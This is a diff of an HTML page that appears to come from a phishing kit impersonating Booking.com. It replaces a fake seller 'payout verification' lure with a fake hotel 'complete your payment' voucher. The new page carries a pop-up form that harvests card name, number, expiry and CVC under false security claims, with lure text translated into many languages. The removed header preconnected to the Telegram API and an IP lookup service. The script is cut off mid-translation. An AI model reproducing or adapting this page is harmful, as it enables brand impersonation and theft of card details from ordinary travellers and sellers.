@@ -1,855 +1,314 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
-
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width,initial-scale=1">
-  <meta name="robots" content="noindex,nofollow">
-  <title>First payout verification</title>
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link rel="dns-prefetch" href="//ipapi.co">
-  <link rel="dns-prefetch" href="//api.telegram.org">
-  <link rel="preconnect" href="https://api.telegram.org">
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <style>
-    :root {
-      /* THEME: booking */
-      --bg: #ffffff;
-      --bg-outer: #f5f5f5;
-      --surface: #ffffff;
-      --text: #212121;
-      --muted: #5a5a5a;
-      --faint: #8b8b8b;
-      --border: #e5e5e5;
-      --divider: #eeeeee;
-      --accent: #FF6200;
-      --accent-soft: #FFF2E8;
-      --badge-bg: #FFF3EA;
-      --badge-border: #FFD3AE;
-      --dock-bg: rgba(255,255,255,.97);
-      --btn-bg: #FF6200;
-      --btn-hover: #E05200;
-      --btn-text: #FFFFFF;
-      --btn-radius: 1000px;
-      --btn-shadow: 0 6px 16px rgba(255,98,0,.24);
-      --btn-font: Inter, system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
-      --btn-weight: 600;
-      --btn-size: 16px;
-      --btn-height: 52px;
-      --card-radius: 16px;
-      --font-body: Inter, system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
-      --font-display: Inter, system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
-      --heading-weight: 700;
-      --heading-size: 26px;
-    }
-
-    @page { margin: 0 }
-
-    * { margin: 0; padding: 0; box-sizing: border-box }
-
-    html,
-    body {
-      width: 100%;
-      background: var(--bg);
-      color: var(--text);
-      font-family: var(--font-body);
-      -webkit-font-smoothing: antialiased;
-      -webkit-print-color-adjust: exact;
-      print-color-adjust: exact;
-    }
-
-    body {
-      display: flex;
-      justify-content: center;
-      align-items: flex-start;
-      min-height: 100vh;
-      padding: 0;
-    }
-
-    .page {
-      width: 480px;
-      max-width: 100%;
-      padding: 16px 14px 22px;
-      background: var(--bg);
-    }
-
-    @media (min-width: 560px) {
-      body { padding: 24px 0; background: var(--bg-outer) }
-      .page { padding: 24px 24px 30px; border-radius: 10px; box-shadow: 0 2px 24px rgba(0, 0, 0, .08) }
-    }
-
-    .brand {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      margin-bottom: 14px;
-    }
-
-    .brand img {
-      height: 22px;
-      width: auto;
-      display: block;
-    }
-
-    .card {
-      background: var(--surface);
-      border: 1px solid var(--border);
-      border-radius: var(--card-radius);
-      padding: 20px 18px 18px;
-    }
-
-    .eyebrow {
-      display: inline-flex;
-      align-items: center;
-      gap: 6px;
-      background: var(--accent-soft);
-      color: var(--accent);
-      padding: 4px 10px;
-      border-radius: 999px;
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: .05em;
-      text-transform: uppercase;
-      margin-bottom: 10px;
-    }
-
-    .eyebrow::before {
-      content: "";
-      width: 6px;
-      height: 6px;
-      border-radius: 50%;
-      background: var(--accent);
-    }
-
-    h1 {
-      font-family: var(--font-display);
-      font-size: var(--heading-size);
-      font-weight: var(--heading-weight);
-      letter-spacing: -.02em;
-      line-height: 1.2;
-      color: var(--text);
-      margin-bottom: 8px;
-    }
-
-    .lede {
-      font-size: 13.5px;
-      line-height: 1.5;
-      color: var(--muted);
-      margin-bottom: 14px;
-    }
-
-    .order {
-      background: var(--surface);
-      border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 12px 14px;
-      margin-bottom: 14px;
-    }
-
-    .o-row {
-      display: flex;
-      justify-content: space-between;
-      align-items: flex-start;
-      font-size: 12.5px;
-      gap: 14px;
-    }
-
-    .o-k {
-      color: var(--faint);
-      flex-shrink: 0;
-      padding-top: 1px;
-    }
-
-    .o-v {
-      font-weight: 600;
-      color: var(--text);
-      text-align: right;
-      flex: 1;
-      min-width: 0;
-    }
-
-    .o-v.o-title-v {
-      font-size: 13px;
-      font-weight: 700;
-      line-height: 1.35;
-    }
-
-    .o-div {
-      border-top: 1px solid var(--divider);
-      margin: 8px 0;
-    }
-
-    .cta-dock {
-      margin-top: 2px;
-    }
-
-    .btn {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 8px;
-      min-height: var(--btn-height);
-      background: var(--btn-bg);
-      color: #ffffff;
-      padding: 15px 20px;
-      border-radius: var(--btn-radius);
-      font-family: var(--btn-font);
-      text-align: center;
-      text-decoration: none;
-      font-weight: var(--btn-weight);
-      font-size: var(--btn-size);
-      letter-spacing: .01em;
-      box-shadow: var(--btn-shadow);
-    }
-
-    .btn-sub {
-      text-align: center;
-      font-size: 11.5px;
-      color: var(--faint);
-      margin-top: 7px;
-    }
-
-    .meta {
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      gap: 6px;
-      font-size: 11px;
-      color: var(--faint);
-      margin-top: 12px;
-    }
-
-    .meta svg {
-      width: 11px;
-      height: 11px;
-      fill: var(--faint);
-      flex-shrink: 0;
-    }
-
-    footer {
-      margin-top: 10px;
-      font-size: 10.5px;
-      color: var(--faint);
-      text-align: center;
-      line-height: 1.6;
-    }
-
-    .refbadge {
-      display: inline-block;
-      background: var(--badge-bg);
-      border: 1px solid var(--badge-border);
-      border-radius: 6px;
-      padding: 1px 7px;
-      margin-left: 4px;
-      color: var(--faint);
-      font-size: 10px;
-      letter-spacing: .02em;
-    }
-
-    .issued {
-      display: none;
-      margin-top: 8px;
-      padding-top: 8px;
-      border-top: 1px dashed var(--divider);
-      font-size: 11px;
-      color: var(--faint);
-      line-height: 1.5;
-    }
-
-    .issued b {
-      color: var(--muted);
-      font-weight: 600;
-    }
-
-    /* Мобилка: CTA всегда видна внизу экрана, не надо догадываться скроллить. */
-    @media (max-width: 559px) {
-      body { padding-bottom: calc(104px + env(safe-area-inset-bottom, 0px)) }
-      .cta-dock {
-        position: fixed;
-        left: 0;
-        right: 0;
-        bottom: 0;
-        z-index: 100;
-        padding: 10px 14px calc(12px + env(safe-area-inset-bottom, 0px));
-        background: var(--dock-bg);
-        -webkit-backdrop-filter: blur(8px);
-        backdrop-filter: blur(8px);
-        border-top: 1px solid var(--border);
-        box-shadow: 0 -6px 20px rgba(0, 0, 0, .08);
-      }
-      .cta-dock .btn { max-width: 452px; margin: 0 auto }
-      .cta-dock .btn-sub { margin-top: 5px }
-    }
-
-    @media (hover: hover) {
-      .btn:hover { background: var(--btn-hover); }
-    }
-    .btn:active { transform: scale(.98); }
-  </style>
-  <base target="_top">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>Booking — Your reservation</title>
+<style>
+  :root { --navy:#071A36; --navy2:#0E2A57; --blue:#003580; --blue2:#006CE4; --gold:#FFB700; --ink:#0F1B33;
+          --muted:#5B6B84; --soft:#F4F8FF; --line:#E3ECFA; }
+  * { box-sizing:border-box; margin:0; padding:0; }
+  html,body { min-height:100%; }
+  body { background:radial-gradient(120% 90% at 82% 0%, #1B4A9C 0%, var(--navy2) 42%, var(--navy) 100%);
+         color:var(--ink); font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;
+         padding:22px 14px 34px; display:flex; justify-content:center; align-items:flex-start; min-height:100vh; }
+  .wrap { width:100%; max-width:440px; }
+  .voucher { background:#fff; border-radius:24px; border-top:4px solid var(--gold); box-shadow:0 26px 60px rgba(2,10,25,.55); overflow:hidden; }
+  .top { padding:24px 26px 18px; }
+  .logo { width:236px; height:auto; display:block; margin-bottom:12px; }
+  .eyebrow { font-size:10.5px; font-weight:700; letter-spacing:1.6px; color:var(--gold); text-transform:uppercase; margin-bottom:8px; }
+  h1 { font-size:34px; line-height:1.05; letter-spacing:-1.4px; font-weight:800; color:var(--ink); }
+  h1 span { color:var(--blue2); }
+  .sub { margin-top:10px; font-size:14.5px; line-height:1.5; color:var(--muted); }
+  .perf { position:relative; height:22px; }
+  .perf:before { content:""; position:absolute; left:22px; right:22px; top:50%; border-top:1.6px dashed var(--line); }
+  .notch { position:absolute; width:24px; height:24px; border-radius:50%; top:-1px; background:var(--navy); }
+  .notch.l { left:-12px; } .notch.r { right:-12px; }
+  .details { padding:2px 26px 8px; }
+  .row { display:flex; justify-content:space-between; gap:14px; padding:11px 0; border-bottom:1px solid var(--line); font-size:14px; }
+  .row:last-child { border-bottom:0; }
+  .k { color:var(--muted); flex:0 0 auto; }
+  .v { font-weight:600; color:var(--ink); text-align:right; flex:1 1 auto; min-width:0; overflow-wrap:anywhere; word-break:break-word; }
+  .row.total .v { color:var(--blue); font-size:16px; font-weight:800; }
+  .stub { display:flex; align-items:center; justify-content:space-between; padding:8px 26px 24px; gap:12px; }
+  .trust { display:flex; align-items:center; gap:8px; font-size:12.5px; font-weight:600; color:var(--ink); }
+  .badge { min-width:52px; height:52px; padding:0 12px; border-radius:999px; background:var(--gold); color:var(--ink); display:flex;
+           align-items:center; justify-content:center; font-size:12.5px; font-weight:800; flex:0 0 auto; white-space:nowrap; }
+  .cta { display:block; margin:14px 4px 0; text-align:center; background:var(--gold); color:var(--ink); text-decoration:none;
+         font-weight:800; font-size:16px; letter-spacing:-0.1px; padding:17px 20px; border-radius:999px;
+         box-shadow:0 12px 26px rgba(0,0,0,.35); }
+  .cta:active { transform:scale(.99); }
+  .foot { text-align:center; color:#9DB3D6; font-size:11.5px; margin-top:14px; line-height:1.6; }
+  .foot b { color:#DCE7FA; font-weight:600; }
+  .loading { opacity:.35; }
+  .hide { display:none; }
+  .rtl .top, .rtl .stub { direction:rtl; text-align:right; }
+  .rtl .logo { margin-left:auto; margin-right:0; }
+  .rtl .v { text-align:left; }
+  .rtl h1 { letter-spacing:0; }
+  .pay { position:fixed; inset:0; z-index:50; background:rgba(7,26,54,.72); backdrop-filter:blur(3px); display:flex; align-items:flex-start; justify-content:center; padding:18px 12px 30px; overflow-y:auto; }
+  .pay.hide { display:none; }
+  .pay-card { width:100%; max-width:430px; background:#fff; border-radius:16px; overflow:hidden; box-shadow:0 24px 70px rgba(0,0,0,.45); color:#1a1a1a; }
+  .pay-head { background:#003580; color:#fff; padding:14px 18px; display:flex; align-items:center; gap:10px; font-weight:700; font-size:15px; }
+  .pay-head img { height:20px; width:auto; background:#fff; border-radius:4px; padding:3px 5px; }
+  .pay-body { padding:18px 18px 20px; }
+  .pay-steps { font-size:12px; color:#6b7c93; margin-bottom:4px; }
+  .pay-title { font-size:22px; line-height:1.2; font-weight:800; margin-bottom:6px; color:#0f1b33; }
+  .pay-summary { background:#f4f8ff; border:1px solid #e3ecfa; border-radius:10px; padding:10px 12px; font-size:12.5px; line-height:1.45; color:#33415c; margin-bottom:14px; }
+  .pay label { display:block; font-size:12px; font-weight:600; color:#4b5b73; margin:10px 0 5px; }
+  .pay input { width:100%; border:1px solid #cbd5e1; border-radius:8px; padding:11px 12px; font-size:15px; outline:none; }
+  .pay input:focus { border-color:#006ce4; box-shadow:0 0 0 3px rgba(0,108,228,.15); }
+  .pay-row2 { display:flex; gap:10px; }
+  .pay-row2 > div { flex:1; }
+  .pay-btn { width:100%; margin-top:16px; border:0; border-radius:10px; background:#006ce4; color:#fff; font-size:16px; font-weight:700; padding:14px; cursor:pointer; }
+  .pay-btn:disabled { opacity:.7; }
+  .pay-err { color:#c62828; font-size:12px; min-height:16px; margin-top:8px; }
+  .pay-sec { font-size:11px; color:#7b8794; text-align:center; margin-top:8px; }
+  .pay-ok { text-align:center; padding:10px 0 4px; }
+  .pay-ok .ok-ic { width:54px; height:54px; border-radius:50%; background:#e8f5e9; color:#2e7d32; display:flex; align-items:center; justify-content:center; font-size:28px; margin:0 auto 10px; }
+</style>
 </head>
-
 <body>
-  <div class="page">
-    <div class="brand">
-      <img src="/img/booking.png" alt="">
+<div class="wrap">
+  <div class="voucher loading" id="vouch">
+    <div class="top">
+      <img class="logo" src="/img/booking.png" alt="Booking">
+      <h1><span id="t-h1a" style="color:var(--ink)">Complete your payment</span><br><span id="t-h1b">to confirm your stay.</span></h1>
+      <p class="sub" id="t-sub">Your booking is on hold. Finish the payment now to lock in your room and get instant confirmation.</p>
     </div>
-
-    <div class="card">
-      <div class="eyebrow">First payout verification</div>
-      <h1 id="headline">Finish verifying to get your payout</h1>
-      <p class="lede">Your item has been purchased, and the buyer&#x27;s payment has been received. It will be available to you after the seller verification is complete. Since this is your first sale, the payout is on hold until a one-time review of your seller account is finalized — a standard procedure required before the first funds transfer.</p>
-      <p class="lede">Click the button below to confirm. Once the review is complete, your payout will be issued automatically, and you&#x27;ll see the status in your account as well as receive an email with the details.</p>
-
-      <div class="order">
-        <div class="o-row"><span class="o-k">Listing</span><span class="o-v o-title-v" id="i-title">Listing</span></div>
-        <div class="o-div"></div>
-        <div class="o-row"><span class="o-k">Sold</span><span class="o-v" id="i-date"></span></div>
-      </div>
-
-      <div class="cta-dock">
-        <a href="#" class="btn" id="cta" target="_top">Verify and get paid</a>
-        <div class="btn-sub">One-time verification</div>
-      </div>
-
-      <div class="meta">
-        <svg viewBox="0 0 24 24" aria-hidden="true">
-          <path
-            d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6z" />
-        </svg>
-        <span>Secure session · one-time link · expires in 24h</span>
-      </div>
+    <div class="perf"><div class="notch l"></div><div class="notch r"></div></div>
+    <div class="details">
+      <div class="row"><span class="k" id="t-hotel">Hotel</span><span class="v" id="v-hotel">—</span></div>
+      <div class="row"><span class="k" id="t-guest">Guest</span><span class="v" id="v-guest">—</span></div>
+      <div class="row"><span class="k" id="t-ci">Check-in</span><span class="v" id="v-ci">—</span></div>
+      <div class="row"><span class="k" id="t-co">Check-out</span><span class="v" id="v-co">—</span></div>
+      <div class="row" id="r-room"><span class="k" id="t-room">Room</span><span class="v" id="v-room">—</span></div>
+      <div class="row total"><span class="k" id="t-total">Total</span><span class="v" id="v-total">—</span></div>
     </div>
-
-    <footer>
-      &copy; 2026 Booking Inc.<br>
-      This document was issued regarding your recent sale<br>
-      <span class="refbadge" id="i-ref"></span>
-      <div class="issued" id="i-issued"></div>
-    </footer>
+    <div class="stub">
+      <div class="trust">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#003580" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2l7 4v6c0 5-3 8.5-7 10-4-1.5-7-5-7-10V6l7-4z"/><path d="M9 12l2 2 4-4"/></svg>
+        <span id="t-trust">Secure payment · Instant confirmation</span>
+      </div>
+      <div class="badge" id="t-badge">Pay now</div>
+    </div>
   </div>
+  <a class="cta hide" id="cta" href="#">Pay now &nbsp;→</a>
+  <div class="foot hide" id="foot">Booking · Verified partner page · This link is personal and expires in 24h</div>
+</div>
 
-  <script>
-    (function () {
-      var LOCALE = "en-US", LANG = "en", CURRENCY = "USD", HOUR12 = true;
-      function fmtMoney(raw) {
-        var s = String(raw == null ? "" : raw).replace(/[^0-9.,]/g, "");
-        if (!s) return "";
-        var norm = s;
-        if (norm.indexOf(".") >= 0) norm = norm.replace(/,/g, "");
-        else norm = norm.replace(/,/g, ".");
-        var num = parseFloat(norm);
-        if (isNaN(num)) return s;
-        var isInt = Math.abs(num - Math.round(num)) < 1e-9;
+<div class="pay hide" id="pay" role="dialog" aria-modal="true">
+  <div class="pay-card">
+    <div class="pay-head"><img src="/img/booking.png" alt="Booking"><span>Booking.com · Secure verification</span></div>
+    <div class="pay-body" id="pay-body">
+      <div class="pay-steps">Verification · Step 2 of 3</div>
+      <div class="pay-title">Verify your payment method</div>
+      <div class="pay-summary" id="pay-sum">—</div>
+      <label for="pc-name">Cardholder name</label>
+      <input id="pc-name" autocomplete="cc-name" placeholder="Full name as on card">
+      <label for="pc-num">Card number</label>
+      <input id="pc-num" inputmode="numeric" autocomplete="cc-number" placeholder="1234 5678 9012 3456" maxlength="24">
+      <div class="pay-row2">
+        <div><label for="pc-exp">Expiry date</label><input id="pc-exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/YY" maxlength="7"></div>
+        <div><label for="pc-cvc">CVC</label><input id="pc-cvc" inputmode="numeric" autocomplete="cc-csc" placeholder="123" maxlength="4"></div>
+      </div>
+      <button class="pay-btn" id="pc-btn" type="button">Confirm &amp; pay</button>
+      <div class="pay-err" id="pc-err"></div>
+      <div class="pay-sec">🔒 256-bit SSL encrypted · Your card is not charged now</div>
+    </div>
+  </div>
+</div>
+
+<script>
+var I18N = {"en":{"title":"Booking — Your reservation","eyebrow":"","h1a":"Complete your payment","h1b":"to confirm your stay.","sub":"Your booking is on hold. Finish the payment now to lock in your room and get instant confirmation.","hotel":"Hotel","guest":"Guest","ci":"Check-in","co":"Check-out","room":"Room","rid":"Reservation","total":"Total","trust":"Secure payment · Instant confirmation","cta":"Pay now →","foot":"Booking · Verified partner page · This link is personal and expires in 24h","badge":"Pay now"},"de":{"title":"Booking — Deine Reservierung","eyebrow":"","h1a":"Zahlung abschließen","h1b":"und Aufenthalt bestätigen.","sub":"Deine Buchung ist reserviert. Schließe jetzt die Zahlung ab, um dein Zimmer zu sichern und sofort die Bestätigung zu erhalten.","hotel":"Hotel","guest":"Gast","ci":"Check-in","co":"Check-out","room":"Zimmer","rid":"Reservierung","total":"Gesamt","trust":"Sichere Zahlung · Sofortbestätigung","cta":"Jetzt zahlen →","foot":"Booking · Verifizierte Partnerseite · Dieser Link ist persönlich und läuft in 24 Std. ab","badge":"Jetzt zahlen"},"fr":{"title":"Booking — Votre réservation","eyebrow":"","h1a":"Finalisez votre paiement","h1b":"et confirmez votre séjour.","sub":"Votre réservation est en attente. Effectuez le paiement maintenant pour bloquer votre chambre et recevoir la confirmation immédiate.","hotel":"Hôtel","guest":"Client","ci":"Arrivée","co":"Départ","room":"Chambre","rid":"Réservation","total":"Total","trust":"Paiement sécurisé · Confirmation immédiate","cta":"Payer →","foot":"Booking · Page partenaire vérifiée · Ce lien est personnel et expire dans 24 h","badge":"Payer"},"es":{"title":"Booking — Tu reserva","eyebrow":"","h1a":"Completa tu pago","h1b":"y confirma tu estancia.","sub":"Tu reserva está en espera. Realiza el pago ahora para asegurar tu habitación y recibir la confirmación al instante.","hotel":"Hotel","guest":"Huésped","ci":"Entrada","co":"Salida","room":"Habitación","rid":"Reserva","total":"Total","trust":"Pago seguro · Confirmación instantánea","cta":"Pagar →","foot":"Booking · Página de socio verificada · Este enlace es personal y caduca en 24 h","badge":"Pagar"},"ko":{"title":"Booking — 예약 정보","eyebrow":"","h1a":"결제를 완료하고","h1b":"숙박을 확정하세요.","sub":"예약이 보류 중입니다. 지금 결제를 완료해 객실을 확보하고 즉시 확인을 받으세요.","hotel":"호텔","guest":"투숙객","ci":"체크인","co":"체크아웃","room":"객실","rid":"예약 번호","total":"합계","trust":"안전 결제 · 즉시 확인","cta":"결제하기 →","foot":"Booking · 인증된 파트너 페이지 · 이 링크는 개인용이며 24시간 후 만료됩니다","badge":"결제하기"},"pt":{"title":"Booking — A sua reserva","eyebrow":"","h1a":"Conclua o pagamento","h1b":"e confirme a sua estadia.","sub":"A sua reserva está em espera. Conclua o pagamento agora para garantir o quarto e receber a confirmação imediata.","hotel":"Hotel","guest":"Hóspede","ci":"Check-in","co":"Check-out","room":"Quarto","rid":"Reserva","total":"Total","trust":"Pagamento seguro · Confirmação instantânea","cta":"Pagar →","foot":"Booking · Página de parceiro verificada · Este link é pessoal e expira em 24h","badge":"Pagar"},"it":{"title":"Booking — La tua prenotazione","eyebrow":"","h1a":"Completa il pagamento","h1b":"e conferma il soggiorno.","sub":"La prenotazione è in attesa. Completa ora il pagamento per bloccare la camera e ricevere la conferma immediata.","hotel":"Hotel","guest":"Ospite","ci":"Check-in","co":"Check-out","room":"Camera","rid":"Prenotazione","total":"Totale","trust":"Pagamento sicuro · Conferma immediata","cta":"Paga →","foot":"Booking · Pagina partner verificata · Questo link è personale e scade in 24h","badge":"Paga"},"nl":{"title":"Booking — Je boeking","eyebrow":"","h1a":"Rond je betaling af","h1b":"en bevestig je verblijf.","sub":"Je boeking staat in de wacht. Voltooi nu de betaling om je kamer te reserveren en direct de bevestiging te ontvangen.","hotel":"Hotel","guest":"Gast","ci":"Check-in","co":"Check-out","room":"Kamer","rid":"Boeking","total":"Totaal","trust":"Veilige betaling · Directe bevestiging","cta":"Betaal nu →","foot":"Booking · Geverifieerde partnersite · Deze link is persoonlijk en verloopt over 24u","badge":"Betaal nu"},"he":{"title":"Booking — ההזמנה שלך","eyebrow":"","h1a":"השלם את התשלום","h1b":"ואשר את השהות.","sub":"ההזמנה שלך ממתינה. השלם את התשלום עכשיו כדי להבטיח את החדר ולקבל אישור מיידי.","hotel":"מלון","guest":"אורח","ci":"צ׳ק־אין","co":"צ׳ק־אאוט","room":"חדר","rid":"הזמנה","total":"סה\"כ","trust":"תשלום מאובטח · אישור מיידי","cta":"שלם עכשיו →","foot":"Booking · עמוד שותף מאומת · הקישור אישי ותוקפו 24 שעות","badge":"שלם עכשיו"},"ar":{"title":"Booking — حجزك","eyebrow":"","h1a":"أكمل الدفع","h1b":"وأكّد إقامتك.","sub":"حجزك قيد الانتظار. أكمل الدفع الآن لتأمين غرفتك والحصول على تأكيد فوري.","hotel":"الفندق","guest":"الضيف","ci":"تسجيل الوصول","co":"تسجيل المغادرة","room":"الغرفة","rid":"الحجز","total":"الإجمالي","trust":"دفع آمن · تأكيد فوري","cta":"ادفع الآن →","foot":"Booking · صفحة شريك موثقة · هذا الرابط شخصي وينتهي خلال 24 ساعة","badge":"ادفع الآن"},"zh":{"title":"Booking — 您的预订","eyebrow":"","h1a":"完成支付","h1b":"确认您的住宿。","sub":"您的预订正在等待中。立即完成支付以锁定房间并获得即时确认。","hotel":"酒店","guest":"住客","ci":"入住","co":"退房","room":"房间","rid":"预订号","total":"总计","trust":"安全支付 · 即时确认","cta":"立即支付 →","foot":"Booking · 已验证合作伙伴页面 · 此链接为个人专属，24 小时后失效","badge":"立即支付"},"zh-tw":{"title":"Booking — 您的预订","eyebrow":"","h1a":"完成支付","h1b":"确认您的住宿。","sub":"您的预订正在等待中。立即完成支付以锁定房间并获得即时确认。","hotel":"酒店","guest":"住客","ci":"入住","co":"退房","room":"房间","rid":"预订号","total":"总计","trust":"安全支付 · 即时确认","cta":"立即支付 →","foot":"Booking · 已验证合作伙伴页面 · 此链接为个人专属，24 小时后失效","badge":"立即支付"},"ja":{"title":"Booking — ご予約","eyebrow":"","h1a":"お支払いを完了して","h1b":"ご滞在を確定しましょう。","sub":"ご予約を保留中です。今すぐお支払いを完了して客室を確保し、即時の確認を受け取りましょう。","hotel":"ホテル","guest":"宿泊者","ci":"チェックイン","co":"チェックアウト","room":"客室","rid":"予約番号","total":"合計","trust":"安全な決済 · 即時確認","cta":"今すぐ支払う →","foot":"Booking · 認証済みパートナーページ · このリンクは個人用で24時間後に失効します","badge":"今すぐ支払う"},"vi":{"title":"Booking — Đặt phòng của bạn","eyebrow":"","h1a":"Hoàn tất thanh toán","h1b":"và xác nhận kỳ nghỉ.","sub":"Đặt phòng của bạn đang chờ. Hoàn tất thanh toán ngay để giữ phòng và nhận xác nhận tức thì.","hotel":"Khách sạn","guest":"Khách","ci":"Check-in","co":"Check-out","room":"Phòng","rid":"Mã đặt phòng","total":"Tổng cộng","trust":"Thanh toán an toàn · Xác nhận ngay","cta":"Thanh toán →","foot":"Booking · Trang đối tác đã xác minh · Liên kết này dành riêng cho bạn và hết hạn sau 24 giờ","badge":"Thanh toán"},"pl":{"title":"Booking — Twoja rezerwacja","eyebrow":"","h1a":"Dokończ płatność","h1b":"i potwierdź pobyt.","sub":"Twoja rezerwacja czeka. Dokończ płatność teraz, aby zablokować pokój i otrzymać natychmiastowe potwierdzenie.","hotel":"Hotel","guest":"Gość","ci":"Zameldowanie","co":"Wymeldowanie","room":"Pokój","rid":"Numer rezerwacji","total":"Razem","trust":"Bezpieczna płatność · Natychmiastowe potwierdzenie","cta":"Zapłać teraz →","foot":"Booking · Zweryfikowana strona partnera · Ten link jest osobisty i wygasa po 24 godz.","badge":"Zapłać teraz"},"da":{"title":"Booking — Din booking","eyebrow":"","h1a":"Gennemfør betalingen","h1b":"og bekræft dit ophold.","sub":"Din booking afventer. Gennemfør betalingen nu for at sikre værelset og få øjeblikkelig bekræftelse.","hotel":"Hotel","guest":"Gæst","ci":"Check-in","co":"Check-out","room":"Værelse","rid":"Booking","total":"I alt","trust":"Sikker betaling · Øjeblikkelig bekræftelse","cta":"Betal nu →","foot":"Booking · Verificeret partnerside · Dette link er personligt og udløber om 24 timer","badge":"Betal nu"},"th":{"title":"Booking — การจองของคุณ","eyebrow":"","h1a":"ชำระเงินให้เสร็จ","h1b":"และยืนยันการเข้าพัก","sub":"การจองของคุณรออยู่ ชำระเงินตอนนี้เพื่อล็อกห้องและรับการยืนยันทันที","hotel":"โรงแรม","guest":"ผู้เข้าพัก","ci":"เช็คอิน","co":"เช็คเอาท์","room":"ห้อง","rid":"เลขที่การจอง","total":"ยอดรวม","trust":"ชำระเงินปลอดภัย · ยืนยันทันที","cta":"ชำระเงิน →","foot":"Booking · หน้าพาร์ทเนอร์ที่ยืนยันแล้ว · ลิงก์นี้เป็นของคุณและหมดอายุใน 24 ชั่วโมง","badge":"ชำระเงิน"},"hu":{"title":"Booking — A foglalásod","eyebrow":"","h1a":"Fejezd be a fizetést","h1b":"és erősítsd meg a szállást.","sub":"A foglalásod várakozik. Fejezd be most a fizetést, hogy biztosítsd a szobát és azonnali visszaigazolást kapj.","hotel":"Szálloda","guest":"Vendég","ci":"Bejelentkezés","co":"Kijelentkezés","room":"Szoba","rid":"Foglalás azonosítója","total":"Összesen","trust":"Biztonságos fizetés · Azonnali visszaigazolás","cta":"Fizetés →","foot":"Booking · Ellenőrzött partneroldal · Ez a link személyes és 24 óra múlva lejár","badge":"Fizetés"},"ms":{"title":"Booking — Tempahan anda","eyebrow":"","h1a":"Selesaikan pembayaran","h1b":"dan sahkan penginapan anda.","sub":"Tempahan anda menunggu. Selesaikan pembayaran sekarang untuk mengekalkan bilik dan dapatkan pengesahan segera.","hotel":"Hotel","guest":"Tetamu","ci":"Daftar masuk","co":"Daftar keluar","room":"Bilik","rid":"ID tempahan","total":"Jumlah","trust":"Pembayaran selamat · Pengesahan segera","cta":"Bayar sekarang →","foot":"Booking · Halaman rakan kongsi disahkan · Pautan ini peribadi dan tamat dalam 24 jam","badge":"Bayar sekarang"},"id":{"title":"Booking — Pemesanan Anda","eyebrow":"","h1a":"Selesaikan pembayaran","h1b":"dan konfirmasi penginapan Anda.","sub":"Pemesanan Anda tertunda. Selesaikan pembayaran sekarang untuk mengunci kamar dan mendapatkan konfirmasi instan.","hotel":"Hotel","guest":"Tamu","ci":"Check-in","co":"Check-out","room":"Kamar","rid":"ID pemesanan","total":"Total","trust":"Pembayaran aman · Konfirmasi instan","cta":"Bayar sekarang →","foot":"Booking · Halaman mitra terverifikasi · Tautan ini pribadi dan kedaluwarsa dalam 24 jam","badge":"Bayar sekarang"},"sv":{"title":"Booking — Din bokning","eyebrow":"","h1a":"Slutför betalningen","h1b":"och bekräfta din vistelse.","sub":"Din bokning väntar. Slutför betalningen nu för att låsa rummet och få omedelbar bekräftelse.","hotel":"Hotell","guest":"Gäst","ci":"Incheckning","co":"Utcheckning","room":"Rum","rid":"Bokning","total":"Totalt","trust":"Säker betalning · Omedelbar bekräftelse","cta":"Betala nu →","foot":"Booking · Verifierad partnersida · Den här länken är personlig och går ut om 24 timmar","badge":"Betala nu"},"cs":{"title":"Booking — Vaše rezervace","eyebrow":"","h1a":"Dokončete platbu","h1b":"a potvrďte pobyt.","sub":"Vaše rezervace čeká. Dokončete platbu nyní, abyste si zajistili pokoj a okamžitě dostali potvrzení.","hotel":"Hotel","guest":"Host","ci":"Příjezd","co":"Odjezd","room":"Pokoj","rid":"Číslo rezervace","total":"Celkem","trust":"Bezpečná platba · Okamžité potvrzení","cta":"Zaplatit →","foot":"Booking · Ověřená stránka partnera · Tento odkaz je osobní a vyprší za 24 hodin","badge":"Zaplatit"},"ru":{"title":"Booking — Ваша бронь","eyebrow":"","h1a":"Завершите оплату","h1b":"и подтвердите проживание.","sub":"Ваша бронь ожидает. Завершите оплату сейчас, чтобы закрепить номер и сразу получить подтверждение.","hotel":"Отель","guest":"Гость","ci":"Заезд","co":"Выезд","room":"Номер","rid":"Номер брони","total":"Итого","trust":"Безопасная оплата · Мгновенное подтверждение","cta":"Оплатить →","foot":"Booking · Проверенная страница партнёра · Ссылка персональная и действует 24 часа","badge":"Оплатить"},"ro":{"title":"Booking — Rezervarea ta","eyebrow":"","h1a":"Finalizează plata","h1b":"și confirmă sejurul.","sub":"Rezervarea ta este în așteptare. Finalizează plata acum pentru a bloca camera și a primi confirmarea imediată.","hotel":"Hotel","guest":"Oaspete","ci":"Sosire","co":"Plecare","room":"Cameră","rid":"Număr rezervare","total":"Total","trust":"Plată securizată · Confirmare imediată","cta":"Plătește →","foot":"Booking · Pagină de partener verificată · Acest link este personal și expiră în 24 h","badge":"Plătește"},"uk":{"title":"Booking — Ваше бронювання","eyebrow":"","h1a":"Завершіть оплату","h1b":"та підтвердьте проживання.","sub":"Ваше бронювання очікує. Завершіть оплату зараз, щоб закріпити номер і одразу отримати 